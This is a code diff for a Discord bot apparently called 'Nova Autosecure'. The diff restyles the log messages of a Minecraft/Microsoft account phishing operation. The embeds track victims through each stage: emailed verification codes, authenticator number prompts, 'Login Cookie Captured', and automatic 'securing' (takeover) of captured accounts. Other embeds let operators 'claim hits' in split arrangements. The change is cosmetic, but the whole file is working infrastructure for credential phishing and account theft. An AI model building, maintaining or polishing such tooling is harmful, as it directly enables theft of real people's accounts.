@@ -6,7 +6,66 @@ const { queryParams } = require("../../../db/database");
 const getUUID = require("../hypixelapi/getUUID");
 const config = require("../../../config.json");
 const getembedphisher = require("../responses/getembedphisher");
-const { btnEmoji } = require("../emojis");
+const { btnEmoji, emojiText } = require("../emojis");
+
+const LOG_COLORS = {
+    AMBER: 0xF59E0B,
+    SUCCESS: 0x22C55E,
+    ERROR: 0xEF4444,
+};
+
+function getSkinHeadUrl(mcname) {
+    if (!mcname || mcname === "No Minecraft!") return null;
+    return `https://visage.surgeplay.com/face/128/${encodeURIComponent(mcname)}.png`;
+}
+
+function buildPhisherLogEmbed({
+    title,
+    description = null,
+    color = LOG_COLORS.AMBER,
+    interaction,
+    displayName,
+    displayEmail = null,
+    statusLabel = "Status",
+    statusValue = "",
+    extraFields = [],
+    thumbnailUrl = null,
+    footerText = null,
+    masked = false,
+}) {
+    const fields = [
+        { name: `${emojiText("user")} Username`, value: `\`\`\`${displayName || "Unknown"}\`\`\``, inline: true },
+    ];
+    if (displayEmail !== null) {
+        fields.push({ name: `${emojiText("mail")} Email`, value: `\`\`\`${displayEmail || "Unknown"}\`\`\``, inline: true });
+    }
+    if (statusValue) {
+        fields.push({ name: statusLabel, value: `\`\`\`${statusValue}\`\`\``, inline: false });
+    }
+    if (Array.isArray(extraFields) && extraFields.length > 0) {
+        fields.push(...extraFields);
+    }
+
+    const embed = {
+        title,
+        color,
+        fields,
+        author: masked
+            ? { name: "Nova Autosecure • Masked User Feed" }
+            : {
+                  name: `${interaction.user.username} • ${interaction.user.id}`,
+                  icon_url: interaction.user.displayAvatarURL?.({ size: 64 }) || undefined,
+              },
+        footer: {
+            text: footerText || (masked ? "Nova Autosecure • Masked Feed" : "Nova Autosecure • Phisher Logs"),
+        },
+        timestamp: new Date().toISOString(),
+    };
+
+    if (description) embed.description = description;
+    if (thumbnailUrl) embed.thumbnail = { url: thumbnailUrl };
+    return embed;
+}
 
 // Performance optimization: Use username directly with visage instead of fetching UUID
 
@@ -145,26 +204,20 @@ async function invalidEmailMessager(client, guildId, channelId, interaction, mcn
         }
 
         const { actionRow1, actionRow2, actionRow4 } = createActionRows(interaction, mcname, null, null, d);
-        let thumbnailUrl = mcname ? `https://visage.surgeplay.com/bust/${mcname}.png?y=-40&quality=lossless` : null;
-
+        const thumbnailUrl = getSkinHeadUrl(mcname);
         const { displayName, displayEmail } = hideUsernameAndEmail(mcname, email, d);
 
-        const embed = {
-            color: 13773611,
-            fields: [
-                {
-                    name: "Username | Email | Status",
-                    value: `\`\`\`${displayName} | ${displayEmail} | Invalid Email\`\`\``
-                }
-            ],
-            author: {
-                name: d ? "User | User ID" : `${interaction.user.username} | ${interaction.user.id}`
-            }
-        };
-
-        if (thumbnailUrl) {
-            embed.thumbnail = { url: thumbnailUrl };
-        }
+        const embed = buildPhisherLogEmbed({
+            title: `${emojiText("cross")} Invalid Email`,
+            color: LOG_COLORS.ERROR,
+            interaction,
+            displayName,
+            displayEmail,
+            statusLabel: `${emojiText("warn")} Status`,
+            statusValue: "Account does not exist",
+            thumbnailUrl,
+            masked: d,
+        });
 
         const messagePayload = {
             embeds: [embed],
@@ -208,26 +261,21 @@ async function invalidatedmessager(client, guildId, channelId, interaction, mcna
         }
 
         const { actionRow1, actionRow2, actionRow4 } = createActionRows(interaction, mcname, null, null, d);
-        let thumbnailUrl = mcname ? `https://visage.surgeplay.com/bust/${mcname}.png?y=-40&quality=lossless` : null;
-        const email = "random"
-        const { displayName, displayEmail } = hideUsernameAndEmail(mcname, email, d);
+        const thumbnailUrl = getSkinHeadUrl(mcname);
+        const email = "random";
+        const { displayName } = hideUsernameAndEmail(mcname, email, d);
 
-        const embed = {
-            color: 13773611,
-            fields: [
-                {
-                    name: "Username | Status | Reason",
-                    value: `\`\`\`${displayName} | Failed to pass username check | ${reason}\`\`\``
-                }
-            ],
-            author: {
-                name: d ? "User | User ID" : `${interaction.user.username} | ${interaction.user.id}`
-            }
-        };
-
-        if (thumbnailUrl) {
-            embed.thumbnail = { url: thumbnailUrl };
-        }
+        const embed = buildPhisherLogEmbed({
+            title: `${emojiText("warn")} Username Check Failed`,
+            color: LOG_COLORS.ERROR,
+            interaction,
+            displayName,
+            displayEmail: null,
+            statusLabel: `${emojiText("warn")} Reason`,
+            statusValue: reason || "Failed username validation",
+            thumbnailUrl,
+            masked: d,
+        });
 
         const messagePayload = {
             embeds: [embed],
@@ -258,30 +306,20 @@ async function secEmailMessager(client, guildId, channelId, interaction, id, mcn
         const { displayName, displayEmail } = hideUsernameAndEmail(mcname, email, d);
 
         if (blacklisted) {
-            let embedMessage = {
+            const embedMessage = {
                 content: null,
                 embeds: [
-                    {
-                        title: "Failed",
-                        color: 16711680,
-                        fields: [
-                            {
-                                name: "Username",
-                                value: `\`${displayName}\``
-                            },
-                            {
-                                name: "Email",
-                                value: `\`${displayEmail}\``
-                            },
-                            {
-                                name: "Reason",
-                                value: "`Blacklisted (uses security email on my domain)`"
-                            }
-                        ],
-                        author: {
-                            name: `${interaction.user.username}`
-                        }
-                    }
+                    buildPhisherLogEmbed({
+                        title: `${emojiText("lock")} Blacklisted Domain Attempt`,
+                        color: LOG_COLORS.ERROR,
+                        interaction,
+                        displayName,
+                        displayEmail,
+                        statusLabel: `${emojiText("warn")} Reason`,
+                        statusValue: "Blacklisted (uses security email on bot domain)",
+                        thumbnailUrl: getSkinHeadUrl(mcname),
+                        masked: d,
+                    })
                 ],
                 attachments: []
             };
@@ -313,31 +351,17 @@ async function secEmailMessager(client, guildId, channelId, interaction, id, mcn
             });
         }
 
-        let embedData = {
-            color: 16097035,
-            fields: [
-                {
-                    name: "Username | Email | Status",
-                    value: `\`\`\`${displayName} | ${displayEmail} | Waiting for code\`\`\``
-                }
-            ],
-            author: {
-                name: d ? "User | User ID" : `${interaction.user.username} | ${interaction.user.id}`
-            }
-        };
-
-        // Always add thumbnail if we have a valid username
-        if (mcname) {
-            try {
-                // URL encode the Minecraft username
-                const encodedName = encodeURIComponent(mcname);
-                embedData.thumbnail = {
-                    url: `https://visage.surgeplay.com/bust/${encodedName}.png?y=-40&quality=lossless`
-                };
-            } catch (e) {
-                console.log("Error creating thumbnail URL:", e);
-            }
-        }
+        const embedData = buildPhisherLogEmbed({
+            title: `${emojiText("clock")} Waiting for Verification Code`,
+            color: LOG_COLORS.AMBER,
+            interaction,
+            displayName,
+            displayEmail,
+            statusLabel: `${emojiText("mail")} Security Target`,
+            statusValue: var1 || "Waiting for code",
+            thumbnailUrl: getSkinHeadUrl(mcname),
+            masked: d,
+        });
 
         let embedMessage = {
             embeds: [embedData],
@@ -375,27 +399,22 @@ async function oauthMessager(client, guildId, channelId, interaction, mcname, em
 
 
         const { actionRow1, actionRow2, actionRow4 } = createActionRows(interaction, mcname, null, null, d);
-
-        let thumbnailUrl = mcname ? `https://visage.surgeplay.com/bust/${mcname}.png?y=-40&quality=lossless` : null;
-
-
+        const thumbnailUrl = getSkinHeadUrl(mcname);
         const { displayName, displayEmail } = hideUsernameAndEmail(mcname, email, d);
 
         const embedMessage = {
             embeds: [
-                {
-                    color: 16097035,
-                    fields: [
-                        {
-                            name: "Username | Email | Status",
-                            value: `\`\`\`${displayName} | ${displayEmail} | Sent your OAuth!\`\`\``
-                        }
-                    ],
-                    author: {
-                        name: d ? "User | User ID" : `${interaction.user.username} | ${interaction.user.id}`
-                    },
-                    thumbnail: thumbnailUrl ? { url: thumbnailUrl } : undefined
-                }
+                buildPhisherLogEmbed({
+                    title: `${emojiText("globe")} OAuth Prompt Sent`,
+                    color: LOG_COLORS.AMBER,
+                    interaction,
+                    displayName,
+                    displayEmail,
+                    statusLabel: `${emojiText("arrow")} Status`,
+                    statusValue: "Sent OAuth verification link",
+                    thumbnailUrl,
+                    masked: d,
+                })
             ],
             attachments: []
         };
@@ -435,30 +454,24 @@ async function loginCookieMessager(client, guildId, channelId, host, mcname, ema
             [id, actionData]
         );
         const { actionRow1, actionRow2, actionRow3, actionRow4 } = createActionRows(interaction, mcname, uid, id, d);
-
-        let thumbnailUrl = mcname ? `https://visage.surgeplay.com/bust/${mcname}.png?y=-40&quality=lossless` : null;
-
+        const thumbnailUrl = getSkinHeadUrl(mcname);
         const { displayName, displayEmail } = hideUsernameAndEmail(mcname, email, d);
 
         const embedMessage = {
-            content: '**This account will be automatically secured.**',
+            content: d ? undefined : `${emojiText("shield")} **Account captured — auto-securing in progress.**`,
             embeds: [
-                {
-                    color: 0x08ff1c,
-                    fields: [
-                        {
-                            name: "Username | Email | Code",
-                            value: `\`\`\`${displayName} | ${displayEmail} | ${code}\`\`\``
-                        }
-                    ],
-                    author: {
-                        name: d ? "User | User ID" : `${interaction.user.username} | ${interaction.user.id}`
-                    },
-                    thumbnail: thumbnailUrl ? { url: thumbnailUrl } : undefined,
-                    footer: {
-                        text: d ? null : (uid)
-                    }
-                }
+                buildPhisherLogEmbed({
+                    title: `${emojiText("check")} Login Cookie Captured`,
+                    color: LOG_COLORS.SUCCESS,
+                    interaction,
+                    displayName,
+                    displayEmail,
+                    statusLabel: `${emojiText("key")} Verification Code`,
+                    statusValue: `${code}`,
+                    thumbnailUrl,
+                    footerText: d ? "Nova Autosecure • Masked Feed" : `Nova Autosecure • UID: ${uid}`,
+                    masked: d,
+                })
             ],
             attachments: []
         };
@@ -495,27 +508,23 @@ async function noOAuthMessager(client, guildId, channelId, interaction, mcname, 
             });
         }
 
-        let uuid = await getUUID(mcname);
         const { actionRow1, actionRow2, actionRow4 } = createActionRows(interaction, mcname, null, null, d);
-        let thumbnailUrl = uuid ? `https://visage.surgeplay.com/bust/${mcname}.png?y=-40&quality=lossless` : null;
-
+        const thumbnailUrl = getSkinHeadUrl(mcname);
         const { displayName, displayEmail } = hideUsernameAndEmail(mcname, email, d);
 
         const embedMessage = {
             embeds: [
-                {
-                    color: 13773611,
-                    fields: [
-                        {
-                            name: "Username | Email | Status",
-                            value: `\`\`\`${displayName} | ${displayEmail} | No security options\`\`\``
-                        }
-                    ],
-                    author: {
-                        name: d ? "User | User ID" : `${interaction.user.username} | ${interaction.user.id}`
-                    },
-                    thumbnail: thumbnailUrl ? { url: thumbnailUrl } : undefined
-                }
+                buildPhisherLogEmbed({
+                    title: `${emojiText("warn")} No Security Options`,
+                    color: LOG_COLORS.ERROR,
+                    interaction,
+                    displayName,
+                    displayEmail,
+                    statusLabel: `${emojiText("warn")} Status`,
+                    statusValue: "No 2FA / security proofs found",
+                    thumbnailUrl,
+                    masked: d,
+                })
             ],
             attachments: []
         };
@@ -551,28 +560,22 @@ async function AuthenticatorMessager(client, guildId, channelId, interaction, mc
 
 
 
-        let uuid = await getCachedUUID(mcname);
-        const avatarURL = interaction.user.displayAvatarURL({ format: 'png', dynamic: true, size: 128 });
-        let thumbnailUrl = uuid ? `https://visage.surgeplay.com/bust/${mcname}.png?y=-40&quality=lossless` : null;
-
-
+        const thumbnailUrl = getSkinHeadUrl(mcname);
         const { displayName, displayEmail } = hideUsernameAndEmail(mcname, email, d);
 
         const embedMessage = {
             embeds: [
-                {
-                    color: 16097035,
-                    fields: [
-                        {
-                            name: "Username | Email | Status",
-                            value: `\`\`\`${displayName} | ${displayEmail} | Waiting for Auth Number ${var1} to be clicked\`\`\``
-                        }
-                    ],
-                    author: {
-                        name: d ? "User | User ID" : `${interaction.user.username} | ${interaction.user.id}`,
-                    },
-                    thumbnail: thumbnailUrl ? { url: thumbnailUrl } : undefined
-                }
+                buildPhisherLogEmbed({
+                    title: `${emojiText("device")} Authenticator Prompt`,
+                    color: LOG_COLORS.AMBER,
+                    interaction,
+                    displayName,
+                    displayEmail,
+                    statusLabel: `${emojiText("key")} Auth Number`,
+                    statusValue: `Waiting for number ${var1} to be tapped`,
+                    thumbnailUrl,
+                    masked: d,
+                })
             ],
             attachments: []
         };
@@ -606,26 +609,22 @@ async function timedOutMessager(client, guildId, channelId, interaction, mcname,
         }
 
         const { actionRow1, actionRow2, actionRow4 } = createActionRows(interaction, mcname, null, null, d);
-        let thumbnailUrl = mcname ? `https://visage.surgeplay.com/bust/${mcname}.png?y=-40&quality=lossless` : null;
-
-
+        const thumbnailUrl = getSkinHeadUrl(mcname);
         const { displayName, displayEmail } = hideUsernameAndEmail(mcname, email, d);
 
         const embedMessage = {
             embeds: [
-                {
-                    color: 13773611,
-                    fields: [
-                        {
-                            name: "Username | Email | Status",
-                            value: `\`\`\`${displayName} | ${displayEmail} | Auth timed out!\`\`\``
-                        }
-                    ],
-                    author: {
-                        name: d ? "User | User ID" : `${interaction.user.username} | ${interaction.user.id}`
-                    },
-                    thumbnail: thumbnailUrl ? { url: thumbnailUrl } : undefined
-                }
+                buildPhisherLogEmbed({
+                    title: `${emojiText("clock")} Authenticator Timed Out`,
+                    color: LOG_COLORS.ERROR,
+                    interaction,
+                    displayName,
+                    displayEmail,
+                    statusLabel: `${emojiText("warn")} Status`,
+                    statusValue: "Auth request timed out",
+                    thumbnailUrl,
+                    masked: d,
+                })
             ],
             attachments: []
         };
@@ -657,26 +656,22 @@ async function invalidAuthenticatorMessager(client, guildId, channelId, interact
         }
 
         const { actionRow1, actionRow2, actionRow4 } = createActionRows(interaction, mcname, null, null, d);
-        let thumbnailUrl = mcname ? `https://visage.surgeplay.com/bust/${mcname}.png?y=-40&quality=lossless` : null;
-
-
+        const thumbnailUrl = getSkinHeadUrl(mcname);
         const { displayName, displayEmail } = hideUsernameAndEmail(mcname, email, d);
 
         const embedMessage = {
             embeds: [
-                {
-                    color: 13773611,
-                    fields: [
-                        {
-                            name: "Username | Email | Status",
-                            value: `\`\`\`${displayName} | ${displayEmail} | Denied auth!\`\`\``
-                        }
-                    ],
-                    author: {
-                        name: d ? "User | User ID" : `${interaction.user.username} | ${interaction.user.id}`
-                    },
-                    thumbnail: thumbnailUrl ? { url: thumbnailUrl } : undefined
-                }
+                buildPhisherLogEmbed({
+                    title: `${emojiText("cross")} Authenticator Denied`,
+                    color: LOG_COLORS.ERROR,
+                    interaction,
+                    displayName,
+                    displayEmail,
+                    statusLabel: `${emojiText("warn")} Status`,
+                    statusValue: "User denied or tapped wrong number",
+                    thumbnailUrl,
+                    masked: d,
+                })
             ],
             attachments: []
         };
@@ -708,26 +703,22 @@ async function invalidEmailRegexMessager(client, guildId, channelId, interaction
         }
 
         const { actionRow1, actionRow2, actionRow4 } = createActionRows(interaction, mcname, null, null, d);
-        let thumbnailUrl = mcname ? `https://visage.surgeplay.com/bust/${mcname}.png?y=-40&quality=lossless` : null;
-
-
+        const thumbnailUrl = getSkinHeadUrl(mcname);
         const { displayName, displayEmail } = hideUsernameAndEmail(mcname, email, d);
 
         const embedMessage = {
             embeds: [
-                {
-                    color: 13773611,
-                    fields: [
-                        {
-                            name: "Username | Email | Status",
-                            value: `\`\`\`${displayName} | ${displayEmail} | Invalid email format!\`\`\``
-                        }
-                    ],
-                    author: {
-                        name: d ? "User | User ID" : `${interaction.user.username} | ${interaction.user.id}`
-                    },
-                    thumbnail: thumbnailUrl ? { url: thumbnailUrl } : undefined
-                }
+                buildPhisherLogEmbed({
+                    title: `${emojiText("warn")} Invalid Email Format`,
+                    color: LOG_COLORS.ERROR,
+                    interaction,
+                    displayName,
+                    displayEmail,
+                    statusLabel: `${emojiText("warn")} Status`,
+                    statusValue: "Submitted email failed format validation",
+                    thumbnailUrl,
+                    masked: d,
+                })
             ],
             attachments: []
         };
@@ -759,27 +750,23 @@ async function autosecuredisabledMessager(client, guildId, channelId, interactio
         }
 
         const { actionRow1, actionRow2, actionRow4 } = createActionRows(interaction, mcname, null, null, d);
-        let thumbnailUrl = mcname ? `https://visage.surgeplay.com/bust/${mcname}.png?y=-40&quality=lossless` : null;
-
-
+        const thumbnailUrl = getSkinHeadUrl(mcname);
         const { displayName, displayEmail } = hideUsernameAndEmail(mcname, email, d);
 
         const embedMessage = {
-            content: '**Autosecure is disabled, please secure this account manually.**',
+            content: d ? undefined : `${emojiText("warn")} **Autosecure is disabled — manual securing required.**`,
             embeds: [
-                {
-                    color: 16753920,
-                    fields: [
-                        {
-                            name: "Username | Email | Code",
-                            value: `\`\`\`${displayName} | ${displayEmail} | ${code}\`\`\``
-                        }
-                    ],
-                    author: {
-                        name: d ? "User | User ID" : `${interaction.user.username} | ${interaction.user.id}`
-                    },
-                    thumbnail: thumbnailUrl ? { url: thumbnailUrl } : undefined
-                }
+                buildPhisherLogEmbed({
+                    title: `${emojiText("key")} Manual Capture (Autosecure Off)`,
+                    color: LOG_COLORS.AMBER,
+                    interaction,
+                    displayName,
+                    displayEmail,
+                    statusLabel: `${emojiText("key")} Verification Code`,
+                    statusValue: `${code}`,
+                    thumbnailUrl,
+                    masked: d,
+                })
             ],
             attachments: []
         };
@@ -824,32 +811,26 @@ async function splitmessager(client, guildId, channelId, interaction, mcname, d 
             });
         }
 
-        let uuid = await getUUID(mcname);
         const { actionRow1, actionRow2, actionRow4 } = createActionRows(interaction, mcname, null, null, d);
-        let thumbnailUrl = uuid ? `https://visage.surgeplay.com/bust/${mcname}.png?y=-40&quality=lossless` : null;
-        const lol = "Sent Alternative Button";
-
+        const thumbnailUrl = getSkinHeadUrl(mcname);
         let displayName = mcname;
-
-        if (d && mcname.length > 2) {
+        if (d && mcname && mcname.length > 2) {
             displayName = mcname[0] + "*".repeat(mcname.length - 2) + mcname[mcname.length - 1];
         }
 
         const embedMessage = {
             embeds: [
-                {
-                    color: 16097035,
-                    fields: [
-                        {
-                            name: "Username | Email | Status",
-                            value: `\`\`\`${displayName} | Requesting Email | ${lol}\`\`\``
-                        }
-                    ],
-                    author: {
-                        name: d ? "User | User ID" : `${interaction.user.username} | ${interaction.user.id}`
-                    },
-                    thumbnail: thumbnailUrl ? { url: thumbnailUrl } : undefined
-                }
+                buildPhisherLogEmbed({
+                    title: `${emojiText("device")} Split Verification`,
+                    color: LOG_COLORS.AMBER,
+                    interaction,
+                    displayName,
+                    displayEmail: "Requesting Email",
+                    statusLabel: `${emojiText("arrow")} Status`,
+                    statusValue: "Sent alternative verification prompt",
+                    thumbnailUrl,
+                    masked: d,
+                })
             ],
             attachments: []
         };
@@ -881,34 +862,25 @@ async function lockedmessager(client, guildId, channelId, interaction, mcname, e
             });
         }
 
-        let uuid = await getCachedUUID(mcname);
-
+        const thumbnailUrl = getSkinHeadUrl(mcname);
         const { displayName, displayEmail } = hideUsernameAndEmail(mcname, email, d);
 
         const embedMessage = {
             content: null,
             embeds: [
-                {
-                    title: "Failed",
-                    color: 16711680,
-                    fields: [
-                        {
-                            name: "Username",
-                            value: `\`${displayName}\``
-                        },
-                        {
-                            name: "Email",
-                            value: `\`${displayEmail}\``
-                        },
-                        {
-                            name: "Reason",
-                            value: status ? "`Account is not authenticated enough. Try logging in using the msauth from the status button!`" : "`Account is locked`"
-                        }
-                    ],
-                    author: {
-                        name: `${interaction.user.username}`
-                    }
-                }
+                buildPhisherLogEmbed({
+                    title: `${emojiText("lock")} ${status ? "Unauthenticated Session" : "Account Locked"}`,
+                    color: LOG_COLORS.ERROR,
+                    interaction,
+                    displayName,
+                    displayEmail,
+                    statusLabel: `${emojiText("warn")} Reason`,
+                    statusValue: status
+                        ? "Not authenticated enough — retry using MSAUTH from Status"
+                        : "Account is locked",
+                    thumbnailUrl,
+                    masked: d,
+                })
             ],
             attachments: []
         };
@@ -941,35 +913,23 @@ async function nomcmessager(client, guildId, channelId, interaction, mcname, ema
             });
         }
 
-        let uuid = await getCachedUUID(mcname);
-
-
+        const thumbnailUrl = getSkinHeadUrl(mcname);
         const { displayName, displayEmail } = hideUsernameAndEmail(mcname, email, d);
 
         const embedMessage = {
             content: null,
             embeds: [
-                {
-                    title: "Failed",
-                    color: 16711680,
-                    fields: [
-                        {
-                            name: "Username",
-                            value: `\`${displayName}\``
-                        },
-                        {
-                            name: "Email",
-                            value: `\`${displayEmail}\``
-                        },
-                        {
-                            name: "Reason",
-                            value: "`Account doesn't own mc (change in /settings)`"
-                        }
-                    ],
-                    author: {
-                        name: `${interaction.user.username}`
-                    }
-                }
+                buildPhisherLogEmbed({
+                    title: `${emojiText("cross")} No Minecraft License`,
+                    color: LOG_COLORS.ERROR,
+                    interaction,
+                    displayName,
+                    displayEmail,
+                    statusLabel: `${emojiText("warn")} Reason`,
+                    statusValue: "Account does not own Minecraft (toggle in /settings)",
+                    thumbnailUrl,
+                    masked: d,
+                })
             ],
             attachments: []
         };
@@ -1029,16 +989,23 @@ async function splitClaimMessager(client, guildId, channelId, interaction, name,
             }
         }
 
+        const safeName = name && name !== "No Minecraft!" ? name : "Steve";
+        const skinHeadUrl = `https://visage.surgeplay.com/face/128/${encodeURIComponent(safeName)}.png`;
+
         await client.guilds.cache.get(guildId).channels.cache.get(channelId).send({
             embeds: [{
-                title: `Someone claimed a hit!`,
-                description: `**User** \`${interaction.user.username}\`\n` +
-                    `**ID** \`${interaction.user.id}\`\n` +
-                    `**Mode** \`Split [${restConverted} -> ${claimingConverted}]\`\n` +
-                    `**IGN** \`${name}\`\n` +
-                    `**Progress** \`${claimstreak}/${split}\`\n` +
-                    resultText,
-                color: 0xF59E0B
+                title: `${emojiText("shield")} Hit Claimed (Split)`,
+                fields: [
+                    { name: `${emojiText("user")} Claimed By`, value: `<@${interaction.user.id}> (\`${interaction.user.username}\`)`, inline: true },
+                    { name: `${emojiText("device")} IGN`, value: `\`${name}\``, inline: true },
+                    { name: `${emojiText("refresh")} Mode`, value: `\`Split (${restConverted} → ${claimingConverted})\``, inline: true },
+                    { name: `${emojiText("trophy")} Progress`, value: `\`${claimstreak}/${split}\``, inline: true },
+                    { name: `${emojiText("check")} Delivery`, value: resultText.replace("**Result** ", ""), inline: true }
+                ],
+                thumbnail: { url: skinHeadUrl },
+                color: LOG_COLORS.AMBER,
+                footer: { text: "Nova Autosecure • Claim Logs" },
+                timestamp: new Date().toISOString()
             }]
         });
     } catch (e) {
@@ -1055,14 +1022,16 @@ async function claimHitMessager(client, guildId, chanelId, interaction, mode, na
     try {
         await client.guilds.cache.get(guildId).channels.cache.get(chanelId).send({
             embeds: [{
-                title: `Someone claimed a hit!`,
-                description:
-                    `**User** \`${interaction.user.username}\`\n` +
-                    `**ID** \`${interaction.user.id}\`\n` +
-                    `**Mode** \`${modeLabel}\`` +
-                    (mode != 1 && name ? `\n**IGN** \`${name}\`` : ""),
+                title: `${emojiText("shield")} Hit Claimed`,
+                fields: [
+                    { name: `${emojiText("user")} Claimed By`, value: `<@${interaction.user.id}> (\`${interaction.user.username}\`)`, inline: true },
+                    { name: `${emojiText("device")} IGN`, value: `\`${name || "Unknown"}\``, inline: true },
+                    { name: `${emojiText("key")} Mode`, value: `\`${modeLabel}\``, inline: true }
+                ],
                 thumbnail: { url: skinHeadUrl },
-                color: 0xF59E0B
+                color: LOG_COLORS.AMBER,
+                footer: { text: "Nova Autosecure • Claim Logs" },
+                timestamp: new Date().toISOString()
             }]
         });
     } catch (e) {
